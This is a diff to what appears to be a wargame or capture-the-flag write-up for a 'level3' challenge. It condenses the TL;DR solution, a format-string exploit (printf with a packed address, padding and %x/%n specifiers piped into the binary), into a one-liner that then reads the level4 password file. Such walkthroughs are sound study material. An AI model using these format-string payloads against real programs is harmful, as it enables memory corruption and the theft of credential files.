@@ -15,12 +15,7 @@
 ## TL;DR:
 
 ```bash
-printf '\x8c\x98\x04\x08 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA%%x %%x %%x %%n\n' > /tmp/c && cat /tmp/c - | ./level3
-```
-
-And inside the program:
-```bash
-cat /home/user/level4/.pass
+((printf '\x8c\x98\x04\x08 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA%%x %%x %%x %%n\n'; cat) | ./level3) <<< 'cat /home/user/level4/.pass'
 ```
 
 <br>
